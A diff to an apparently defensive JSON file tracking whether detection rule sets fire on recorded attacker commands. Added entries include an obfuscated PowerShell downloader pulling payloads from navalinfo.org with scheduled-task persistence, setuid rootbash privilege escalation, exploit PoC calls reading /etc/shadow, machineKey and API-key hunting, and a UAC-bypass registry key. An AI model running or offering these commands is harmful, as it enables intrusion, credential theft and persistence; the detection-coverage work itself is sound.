@@ -1,11 +1,11 @@
 {
- "updated": "2026-12-28",
+ "updated": "2026-12-29",
  "commits": {
   "sigma": "7e5653f48a85fd2e12f79f2ead7451776e49dce0",
   "elastic": "ac02ecf0d4129ee9aacb4d547982ae06c8d5435a",
   "splunk": "f6a6e4210c8d88053c8a3d9c0fcadb25db1213ba",
-  "hearth": "ac82a7cee7acb170820a468251561b4539baf58f",
-  "microsoft": "88d56fb0c0f433b949809641be2a02ca253231d0"
+  "hearth": "44c188c3e536e18eaa6c2f207e05eac66a3caff3",
+  "microsoft": "21a2eb28c11d980c93560ffe847a2516fcc75332"
  },
  "entries": {
   "command:* -package http:\\binclloudapp.com\\temp\\..\\validationid\\..\\* /q": {
@@ -500,6 +500,18 @@
    "since": "2026-12-22",
    "history": []
   },
+  "command:chmod 4755 /tmp/rootbash": {
+   "firstReported": "2026-12-17",
+   "outcome": "fires",
+   "since": "2026-12-28",
+   "history": []
+  },
+  "command:chmod 700 /tmp/pwn.sh": {
+   "firstReported": "2026-12-17",
+   "outcome": "fires",
+   "since": "2026-12-28",
+   "history": []
+  },
   "command:chmod a+x esx && chmod 777 esx": {
    "firstReported": "2026-11-06",
    "outcome": "silent",
@@ -510,6 +522,12 @@
    "firstReported": "2026-09-29",
    "outcome": "silent",
    "since": "2026-12-22",
+   "history": []
+  },
+  "command:chown root:root /tmp/rootbash": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
    "history": []
   },
   "command:cipher /w:\\\\?\\a:": {
@@ -768,6 +786,12 @@
    "firstReported": "2021-03-08",
    "outcome": "fires",
    "since": "2026-12-22",
+   "history": []
+  },
+  "command:cmd /c c:\\program files\\windowspowershell\\modules\\pester\\3.4.0\\bin\\pester.bat ;cmd /c for /f %i in (where p*s*ll.?x?) do %i -c $* = silentlycontinue;$*=c:\\users;$*=https:;set-alias john wget;john $*//navalinfo.org/c1/* -outfile $*\\public\\*.pdf;saps $*\\public\\*.pdf;john $*//navalinfo.org/c9/* -outfile $*\\public\\vlc.ezxzez;$*=gci $*\\public\\vlc.ezxzez;ren $*.fullname ($*.name -replace z,);john $*//navalinfo.org/c5/* -outfile $*\\public\\libvlc.dzlzlz;$*=gci $*\\public\\libvlc.dzlzlz;ren $*.fullname ($*.name -replace z,);john $*//navalinfo.org/c6/* -outfile $*\\public\\msvcp140.dzlzlz;nv -n h -va (gci $*\\public\\msvcp140.dzlzlz);ren $*.fullname ($*.name -replace z,);john $*//navalinfo.org/c8/* -outfile $*\\public\\vcruntime140.dzlzlz;nv -n e -va (gci $*\\public\\vcruntime140.dzlzlz);ren $*.fullname ($*.name -replace z,);john $*//navalinfo.org/c7/* -outfile $*\\public\\sys.ini;cpi $*\\public\\*.pdf -destination .;nv -n us -va ([system.security.principal.windowsidentity]::getcurrent().name);nv -n tr -va (new-scheduledtasktrigger -once -at (get-date).addminutes(1) -repetitioninterval (new-timespan -minutes 1) -repetitionduration (new-timespan -days 365));nv -n ac -va (new-scheduledtaskaction -ex vlc -workingdirectory $*\\public);nv -n pr -va (new-scheduledtaskprincipal -userid $*);register-scheduledtask -taskname googleupdatetask -tri $* -action $* -principal $*;erase *8.?n?": {
+   "firstReported": "2026-12-03",
+   "outcome": "fires",
+   "since": "2026-12-28",
    "history": []
   },
   "command:cmd /c c:\\programdata\\anydesk.exe --get-id": {
@@ -1256,6 +1280,12 @@
    "since": "2026-12-22",
    "history": []
   },
+  "command:cmd /c echo nemesiis-rce:*-*$&whoami": {
+   "firstReported": "2026-12-09",
+   "outcome": "weak",
+   "since": "2026-12-28",
+   "history": []
+  },
   "command:cmd /c echo wafrms > \\\\.\\pipe\\wafrms": {
    "firstReported": "2022-11-14",
    "outcome": "fires",
@@ -1344,6 +1374,12 @@
    "firstReported": "2026-09-30",
    "outcome": "silent",
    "since": "2026-12-22",
+   "history": []
+  },
+  "command:cmd /c for /f %i in (where p*s*ll.?x?) do %i -c $* = silentlycontinue;$*=c:\\users; [...] wget http* -outfile $*\\public\\cef_demo.ezxzez -useb;gci $*\\public\\cef_demo.ezxzez | ren -n {$*.name -replace z,}; [...] schtasks /create /sc minute /tn * /tr $*\\public\\cef_demo /f;get-childitem *6.?n? | ri;": {
+   "firstReported": "2026-12-03",
+   "outcome": "inconclusive",
+   "since": "2026-12-28",
    "history": []
   },
   "command:cmd /c for /f tokens=* %g in (dir /b %localappdata%\\google\\chrome\\user data\\profile *) do copy %localappdata%\\google\\chrome\\user data%g\\network\\cookies.bak %localappdata%\\google\\chrome\\user data%g\\cookies /y": {
@@ -2270,6 +2306,12 @@
    "since": "2026-12-22",
    "history": []
   },
+  "command:cmd /c whoami&echo rce:&set /a *-1": {
+   "firstReported": "2026-12-09",
+   "outcome": "weak",
+   "since": "2026-12-28",
+   "history": []
+  },
   "command:cmd /c whoami&hostname": {
    "firstReported": "2026-09-30",
    "outcome": "weak",
@@ -2772,6 +2814,12 @@
    "firstReported": "2024-07-17",
    "outcome": "fires",
    "since": "2026-12-22",
+   "history": []
+  },
+  "command:cp /bin/bash /tmp/rootbash": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
    "history": []
   },
   "command:cp /flash/boot/loader /flash/boot/loader.bak": {
@@ -3332,6 +3380,12 @@
    "since": "2026-12-22",
    "history": []
   },
+  "command:findstr /s /i /c:machinekey c:\\windows\\microsoft.net\\framework64\\v4.0.30319\\config\\*.config": {
+   "firstReported": "2026-12-09",
+   "outcome": "weak",
+   "since": "2026-12-28",
+   "history": []
+  },
   "command:findstr /s /i /m secure.* e:\\content\\info\\app_code\\*.cs 2>nul": {
    "firstReported": "2026-09-30",
    "outcome": "weak",
@@ -3360,6 +3414,12 @@
    "firstReported": "2026-10-15",
    "outcome": "silent",
    "since": "2026-12-22",
+   "history": []
+  },
+  "command:grep -rhoe sk-ant-[a-za-z0-9_-]{40,} \\": {
+   "firstReported": "2026-12-21",
+   "outcome": "silent",
+   "since": "2026-12-28",
    "history": []
   },
   "command:icacls ${filepath} /deny ${currentuser}:(de,dc)": {
@@ -5810,6 +5870,12 @@
    "since": "2026-12-22",
    "history": []
   },
+  "command:pwsh -encodedcommand in templates; /bin/sh via process.start; python toolchain in the pod": {
+   "firstReported": "2026-12-10",
+   "outcome": "fires",
+   "since": "2026-12-28",
+   "history": []
+  },
   "command:python -m cwltool --validate": {
    "firstReported": "2026-12-14",
    "outcome": "silent",
@@ -5876,6 +5942,24 @@
    "since": "2026-12-22",
    "history": []
   },
+  "command:python3 *.py --append /etc/nologin": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
+  "command:python3 *.py --exploit": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
+  "command:python3 *.py --read /etc/shadow --output recovered-shadow --raw-errors": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
   "command:python3 cve-2025-33073.py -u *.com\\jiraservices -p * --attacker-ip * --dns-ip * --dc-fqdn *.*.com --target * --target-ip *": {
    "firstReported": "2026-05-22",
    "outcome": "inconclusive",
@@ -5886,6 +5970,18 @@
    "firstReported": "2026-05-22",
    "outcome": "inconclusive",
    "since": "2026-12-22",
+   "history": []
+  },
+  "command:python3 pocs/cve-2026-50057/postfix_sudo_lpe.py --exploit": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
+  "command:python3 pocs/cve-2026-93645/zmstat_fd_root.py --command id": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
    "history": []
   },
   "command:pythonw -m appclient": {
@@ -6642,6 +6738,12 @@
    "firstReported": "2021-03-08",
    "outcome": "routine",
    "since": "2026-12-22",
+   "history": []
+  },
+  "command:reg query hklm\\software\\microsoft\\asp.net\\4.0.30319.0\\autogenkeys /s": {
+   "firstReported": "2026-12-09",
+   "outcome": "silent",
+   "since": "2026-12-28",
    "history": []
   },
   "command:reg query hklm\\software\\microsoft\\windows defender\\exclusions /s": {
@@ -7742,6 +7844,12 @@
    "since": "2026-12-22",
    "history": []
   },
+  "command:sh restore.sh || exit 90 # [10] restore the original monitor pid as root": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
   "command:sh uname -a ; id ;hostname -i ; ls -la / ; ls -la ~ ;cat /etc/hosts;cat /etc/resolv.conf": {
    "firstReported": "2025-12-12",
    "outcome": "weak",
@@ -7796,10 +7904,46 @@
    "since": "2026-12-22",
    "history": []
   },
+  "command:ssh popcloud@* # thailand, cat telecom (as9335) — cert: *.dltv.ac.th": {
+   "firstReported": "2026-11-11",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
   "command:ssh root@* -r *:* -p22": {
    "firstReported": "2025-08-05",
    "outcome": "fires",
    "since": "2026-12-22",
+   "history": []
+  },
+  "command:ssh root@* # netherlands, zenex 5ive (as209181)": {
+   "firstReported": "2026-11-11",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
+  "command:ssh root@* # us, ionos (as8560) — cert: all-smart.freeddns.org": {
+   "firstReported": "2026-11-11",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
+  "command:ssh sigec@* -p 1702 # france, contabo (as51167) — cert: sp-psdebs.education-bf.com": {
+   "firstReported": "2026-11-11",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
+  "command:sudo /opt/zimbra/libexec/zmmailboxdmgr start \\": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
+  "command:sudo /opt/zimbra/libexec/zmunbound -c /tmp/read.conf 2>&1 # [2] select the attackers configuration": {
+   "firstReported": "2026-12-17",
+   "outcome": "silent",
+   "since": "2026-12-28",
    "history": []
   },
   "command:sudo crictl inspect $(sudo crictl ps -a 2>/dev/null | awk /running/ && $* ~ /(|[[:space:]])workload-a([[:space:]]|$)/ {print $*}) 2>/dev/null | jq .info.pid9072": {
@@ -8492,6 +8636,12 @@
    "since": "2026-12-22",
    "history": []
   },
+  "command:xxd -l 64 *.txt": {
+   "firstReported": "2026-09-14",
+   "outcome": "silent",
+   "since": "2026-12-28",
+   "history": []
+  },
   "command:zsh -c -l source /users/*/.claude/shell-snapshots/snapshot-zsh-*.sh && eval ls -lh /users/*/documents/*/*.xlsx \\\\< /dev/null && pwd -p >| /var/folders/*/claude-*": {
    "firstReported": "2026-07-02",
    "outcome": "inconclusive",
@@ -8610,6 +8760,12 @@
    "firstReported": "2026-09-22",
    "outcome": "depends",
    "since": "2026-12-22",
+   "history": []
+  },
+  "registry:hkcu\\software\\classes\\ms-settings\\shell\\open\\command": {
+   "firstReported": "2026-10-14",
+   "outcome": "depends",
+   "since": "2026-12-28",
    "history": []
   },
   "registry:hkcu\\software\\google\\chrome\\browsercrashrecovery": {
@@ -9174,6 +9330,12 @@
    "firstReported": "2022-06-06",
    "outcome": "depends",
    "since": "2026-12-22",
+   "history": []
+  },
+  "registry:hklm\\system\\currentcontrolset\\control\\session manager": {
+   "firstReported": "2026-10-22",
+   "outcome": "depends",
+   "since": "2026-12-28",
    "history": []
   },
   "registry:hklm\\system\\currentcontrolset\\control\\terminal server": {
@@ -10059,5 +10221,5 @@
    "history": []
   }
  },
- "engine": "86d1995b503d"
+ "engine": "17b536f90c9b"
 }
